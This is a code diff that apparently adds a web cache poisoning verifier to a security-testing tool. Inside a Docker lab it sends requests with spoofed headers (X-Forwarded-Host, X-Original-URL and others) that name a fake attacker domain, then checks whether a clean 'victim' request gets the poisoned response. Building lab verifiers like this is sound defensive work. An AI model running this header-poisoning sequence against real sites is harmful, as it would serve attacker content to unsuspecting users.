@@ -7123,6 +7123,158 @@ def verify_generic_host_header_injection(
             lab.teardown()
 
 
+# Cabeceras tipicamente NO incluidas en la cache key que una app/proxy puede usar para
+# construir contenido que SI queda cacheado (igual que _HOST_HEADER_VARIANTS, pero el oracle
+# de cache poisoning es distinto: no basta con que se refleje en LA MISMA respuesta, hace
+# falta que una peticion VICTIMA posterior y limpia (sin cabecera envenenada) reciba ese
+# mismo contenido envenenado -- eso es lo que demuestra que el cache sirvio la respuesta
+# envenenada a otro cliente.
+_CACHE_POISON_HEADER_VARIANTS = ("X-Forwarded-Host", "X-Forwarded-Scheme", "X-Forwarded-Proto",
+                                  "X-Original-URL", "X-Rewrite-URL", "X-Host")
+
+
+def verify_generic_cache_poisoning(
+    source_dir: str, endpoint: str, http_method: str, parameters,
+    on_step: Optional[Callable[[str], None]] = None,
+    budget_s: float = 900.0, custom_headers: Optional[dict] = None,
+    dockerfile_body: str = "", extra_files: Optional[dict] = None,
+    setup_commands: Optional[List[str]] = None,
+) -> WpVerifyResult:
+    """Verifica Web Cache Poisoning de verdad: no basta con que una cabecera envenenada se
+    refleje en SU PROPIA respuesta (eso es host-header-injection, ver
+    verify_generic_host_header_injection) -- hace falta demostrar que el cache sirvio esa
+    respuesta envenenada a una peticion VICTIMA posterior, limpia, SIN la cabecera atacante.
+    Secuencia por cada cache-buster/variante de cabecera probada:
+      1) baseline: peticion limpia a URL+cache-buster (sin cabecera envenenada) -> guarda cuerpo.
+      2) poison:   misma URL+cache-buster, CON la cabecera envenenada -> si el servidor cachea
+                   esta respuesta bajo esa URL (ignorando la cabecera en la cache key), el
+                   dominio atacante puede quedar en el cuerpo cacheado.
+      3) victim:   misma URL+cache-buster otra vez, headers LIMPIOS (como un usuario real) ->
+                   solo si el dominio atacante aparece AQUI (en una peticion que nunca lo envio)
+                   y NO aparecia en el baseline del paso 1, el poisoning queda demostrado --
+                   el mecanismo de prueba no depende del stack ni de que cabecera exacta use."""
+    step = on_step or (lambda _m: None)
+    res = WpVerifyResult()
+    if not _docker_daemon_ok():
+        res.available = False
+        res.detail = "sin daemon Docker alcanzable"
+        res.limitations.append("verificacion dinamica NO intentada: sin daemon Docker")
+        return res
+
+    boot = _bootstrap_generic_lab(source_dir, step, res, budget_s,
+                                  dockerfile_body=dockerfile_body, extra_files=extra_files,
+                                  setup_commands=setup_commands)
+    if boot is None:
+        return res
+    lab, base_url, container = boot
+    try:
+        m = (http_method or "GET").upper().split("/")[0].split("|")[0].strip() or "GET"
+        payload = dict(parameters) if isinstance(parameters, dict) else dict.fromkeys(parameters or [], "")
+        base_headers = dict(custom_headers or {})
+
+        def _fire(url, headers):
+            return _http_request(m, url, timeout=15,
+                                  data=payload if m != "GET" else None,
+                                  params=payload if m == "GET" else None,
+                                  allow_redirects=False, headers=headers or None)
+
+        tried = []
+        confirmed_entry = None
+        for hname in _CACHE_POISON_HEADER_VARIANTS:
+            token = _token()
+            evil_host = f"binoracle-lab-cachepoison-{token}.invalid"
+            # cache-buster propio por intento: cada cabecera se prueba contra una URL distinta
+            # para que un intento anterior no contamine (ni favorezca) el siguiente.
+            sep = "&" if "?" in (endpoint or "") else "?"
+            url = f"{base_url}{endpoint}{sep}cb={token}"
+            try:
+                baseline = _fire(url, base_headers)
+                baseline_body = getattr(baseline, "text", "") or ""
+            except Exception as e:
+                tried.append({"cabecera": hname, "error_baseline": str(e)})
+                continue
+            if evil_host in baseline_body:
+                # no deberia pasar nunca (token recien generado) pero por si el baseline
+                # ya reflejase el host atacante de alguna forma, descartar este intento
+                continue
+            poisoned_headers = dict(base_headers)
+            poisoned_headers[hname] = evil_host
+            try:
+                _fire(url, poisoned_headers)  # respuesta envenenada: solo importa si queda CACHEADA
+            except Exception as e:
+                tried.append({"cabecera": hname, "error_poison": str(e)})
+                continue
+            try:
+                victim = _fire(url, base_headers)  # peticion LIMPIA, como la victima real
+                victim_body = getattr(victim, "text", "") or ""
+                victim_headers_str = " ".join(f"{k}:{v}" for k, v in
+                                              dict(getattr(victim, "headers", {}) or {}).items())
+            except Exception as e:
+                tried.append({"cabecera": hname, "error_victima": str(e)})
+                continue
+            body_poisoned = evil_host in victim_body
+            header_poisoned = evil_host in victim_headers_str
+            confirmed = body_poisoned or header_poisoned
+            tried.append({"cabecera": hname, "status_victima": victim.status_code,
+                         "cuerpo_envenenado": body_poisoned, "cabecera_envenenada": header_poisoned,
+                         "confirmado": confirmed})
+            if confirmed:
+                confirmed_entry = tried[-1]
+                confirmed_entry["_resp"] = victim
+                confirmed_entry["_where"] = ("cabecera" if header_poisoned else "cuerpo")
+                confirmed_entry["_evil_host"] = evil_host
+                confirmed_entry["_url"] = url
+                break
+
+        res.evidence.update({"base_url": base_url, "contenedor": container, "endpoint": endpoint,
+                             "metodo": m,
+                             "intentos": [{k: v for k, v in t.items() if not k.startswith("_")}
+                                         for t in tried]})
+
+        if confirmed_entry:
+            resp = confirmed_entry.pop("_resp")
+            where = confirmed_entry.pop("_where")
+            evil_host = confirmed_entry.pop("_evil_host")
+            url = confirmed_entry.pop("_url")
+            res.verified = True
+            res.ok = True
+            res.evidence["cabecera_ganadora"] = confirmed_entry["cabecera"]
+            res.evidence["dominio_atacante"] = evil_host
+            res.detail = (f"WEB CACHE POISONING confirmado: una peticion con {confirmed_entry['cabecera']}="
+                          f"{evil_host!r} quedo cacheada, y una peticion VICTIMA posterior y limpia "
+                          f"(sin esa cabecera) a la misma URL recibio el dominio atacante en el {where} "
+                          f"de la respuesta -- el cache sirvio contenido envenenado a un cliente que "
+                          f"nunca envio la cabecera maliciosa")
+            step(f"VERIFICADO: cache envenenado via {confirmed_entry['cabecera']}={evil_host!r}, "
+                 f"servido a peticion victima limpia en {where}.")
+            _add_exploit_evidence(
+                res=res, method=m, url=url, resp_or_body=resp,
+                highlight=evil_host,
+                caption_es=(f"CACHE POISONING CONFIRMADO: peticion victima limpia recibio "
+                            f"{evil_host!r} del cache en {where}"),
+                caption_en=(f"CACHE POISONING CONFIRMED: clean victim request received "
+                            f"{evil_host!r} from cache in {where}"),
+            )
+        else:
+            res.ok = True
+            res.detail = (f"se probaron {len(_CACHE_POISON_HEADER_VARIANTS)} cabeceras "
+                          f"({', '.join(_CACHE_POISON_HEADER_VARIANTS)}) envenenadas y ninguna "
+                          f"peticion VICTIMA posterior y limpia recibio el dominio atacante -- "
+                          f"el cache poisoning no se confirmo (puede que no haya capa de cache "
+                          f"delante, o que la cache key incluya esa cabecera)")
+        return res
+    except subprocess.TimeoutExpired as e:
+        res.detail = _diagnose_infra_error(e, source_dir)
+        return res
+    except Exception as e:
+        res.detail = _diagnose_infra_error(e, source_dir)
+        return res
+    finally:
+        step("desmontando el laboratorio generico (contenedores/red/imagen)...")
+        if lab is not None:
+            lab.teardown()
+
+
 def verify_generic_xss(
     source_dir: str, endpoint: str, http_method: str, parameters,
     xss_param_hint: str = "", on_step: Optional[Callable[[str], None]] = None,
